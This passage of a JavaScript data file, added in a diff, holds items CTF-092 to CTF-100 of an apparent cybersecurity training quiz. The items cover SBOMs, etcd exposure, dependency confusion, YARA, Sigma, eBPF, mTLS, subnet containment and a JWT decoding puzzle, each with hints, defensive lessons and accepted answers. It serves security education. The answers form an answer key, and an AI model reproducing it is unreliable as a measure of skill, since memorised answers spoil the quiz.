+      "hint": "Resource Public Key Infrastructure (4 letters).",
+      "toolHint": "status",
+      "lesson": "Deploying RPKI Route Origin Authorizations (ROAs) + ROV drops unauthorized BGP prefix announcements automatically."
+    },
+    {
+      "num": 92,
+      "id": "CTF-092",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "AppSec & Containers",
+      "title": "Software Bill of Materials Standard",
+      "prompt": "After Log4Shell and XZ Utils supply-chain attacks, governments require a machine-readable inventory of every nested library inside a build. Name this 4-letter acronym.",
+      "answers": [
+        "sbom",
+        "software bill of materials"
+      ],
+      "hint": "Short for Software Bill of Materials.",
+      "toolHint": "status",
+      "lesson": "Generating CycloneDX or SPDX SBOMs in CI lets security teams locate vulnerable transitive dependencies in seconds."
+    },
+    {
+      "num": 93,
+      "id": "CTF-093",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "AppSec & Containers",
+      "title": "Kubernetes Cluster Secret Store",
+      "prompt": "Cloud Audit -> Misconfigured firewall exposed TCP/2379 on a Kubernetes control plane without mTLS, allowing unauthenticated reads of all cluster Secrets. Name this 4-letter datastore.",
+      "answers": [
+        "etcd"
+      ],
+      "hint": "Distributed key-value store backing Kubernetes (4 letters).",
+      "toolHint": "status",
+      "lesson": "Always bind etcd to private interfaces, require mutual TLS client certificates, and enable encryption at rest."
+    },
+    {
+      "num": 94,
+      "id": "CTF-094",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "AppSec & Containers",
+      "title": "Supply Chain Dependency Confusion",
+      "prompt": "An attacker registers a public npm/PyPI package with the exact same name as a company's internal private package at version 99.0.0 so CI installs it. Name this 2-word attack: Dependency _____.",
+      "answers": [
+        "dependency confusion",
+        "confusion",
+        "namespace confusion"
+      ],
+      "hint": "Dependency C________.",
+      "toolHint": "status",
+      "lesson": "Use scoped registries (@org/pkg), lockfiles with SHA-512 integrity hashes, and private registry pinning."
+    },
+    {
+      "num": 95,
+      "id": "CTF-095",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "Malware & MITRE",
+      "title": "Malware Pattern Matching Language",
+      "prompt": "Threat researchers write portable binary and string signature rules (\"rule Suspicious_ELF { strings: ... condition: ... }\") using what 4-letter open-source engine?",
+      "answers": [
+        "yara"
+      ],
+      "hint": "Created by VirusTotal — 4 letters starting with Y.",
+      "toolHint": "status",
+      "lesson": "YARA lets blue teams scan disks, RAM dumps, and uploads deterministically for specific malware family artifacts."
+    },
+    {
+      "num": 96,
+      "id": "CTF-096",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "Malware & MITRE",
+      "title": "Generic SIEM Detection Format",
+      "prompt": "While YARA matches files and Snort/Suricata match packets, what 5-letter YAML open standard writes vendor-neutral SIEM log detection rules?",
+      "answers": [
+        "sigma"
+      ],
+      "hint": "Greek letter (5 letters) — compiles to Splunk, Elastic, Sentinel, QRadar.",
+      "toolHint": "status",
+      "lesson": "Sigma rules allow SOC analysts to share threat-hunting detections across completely different SIEM platforms."
+    },
+    {
+      "num": 97,
+      "id": "CTF-097",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "Linux & Kernel",
+      "title": "In-Kernel Runtime Security Engine",
+      "prompt": "Modern Linux EDR and cloud-native firewalls (Falco, Cilium, Tetragon) trace syscalls and drop malicious packets inside the kernel safely using what 4-letter technology?",
+      "answers": [
+        "ebpf",
+        "bpf"
+      ],
+      "hint": "Extended Berkeley Packet Filter (4 letters).",
+      "toolHint": "status",
+      "lesson": "eBPF provides near-zero-overhead syscall observability and runtime enforcement without risky kernel modules."
+    },
+    {
+      "num": 98,
+      "id": "CTF-098",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "Network Forensics",
+      "title": "Mutual Certificate Authentication",
+      "prompt": "Zero-Trust service meshes require BOTH the server AND the client to present signed X.509 certificates during the TLS handshake. Name this 4-letter protocol shorthand.",
+      "answers": [
+        "mtls",
+        "mutual tls"
+      ],
+      "hint": "m + TLS.",
+      "toolHint": "status",
+      "lesson": "mTLS prevents rogue machines on an internal network from even establishing a TCP application session with APIs."
+    },
+    {
+      "num": 99,
+      "id": "CTF-099",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "Network Forensics",
+      "title": "CIDR /27 Incident Containment",
+      "prompt": "Critical Containment -> Ransomware beacon originated at 10.99.240.142/27. Use \"cidr 10.99.240.142/27\" and submit the exact LAST usable host IP in that subnet.",
+      "answers": [
+        "10.99.240.158"
+      ],
+      "hint": "Run: cidr 10.99.240.142/27 — read \"Usable Range\" end IP!",
+      "toolHint": "cidr",
+      "lesson": "Fast, exact subnet isolation stops lateral spread during live ransomware response without taking down adjacent systems."
+    },
+    {
+      "num": 100,
+      "id": "CTF-100",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "domain": "SOC & Crypto",
+      "title": "Grandmaster Final — Multi-Stage Boss",
+      "prompt": "FINAL BOSS (CTF-100) -> Combine 4 tools on this live artifact! JWT: \"eyJhbGciOiJFZERTQSIsInRpZXIiOiJFTElURSJ9.eyJvcCI6IkNURi0xMDAiLCJwYXlsb2FkIjoiMTIgN2UgNzkgN2UgNjYgNzkgNmEgNzkgNjUgNDcgMWYgNzkgNDkgNjUgNzkgN2QgN2EgNjEgNzkgN2UgNjEgN2QgNDQgN2IgNmQgNjUgMWUgN2QifQ.verified\". Decode JWT -> xor 0x2F <payload> -> rev -> b64dec!",
+      "answers": [
+        "grandmaster_whitehat",
+        "fs{grandmaster_whitehat}"
+      ],
+      "hint": "Chain: jwtdec <tok> -> xor 0x2F <payload> -> rev <out> -> b64dec <out>",
+      "toolHint": "jwtdec",
+      "lesson": "CONGRATULATIONS! You mastered all 100 real-world cybersecurity scenarios across SOC, Crypto, Network, Web, Linux, DFIR, Cloud, AD, Containers, and AI Defense!"
+    }
+  ]
+};
+})(window);
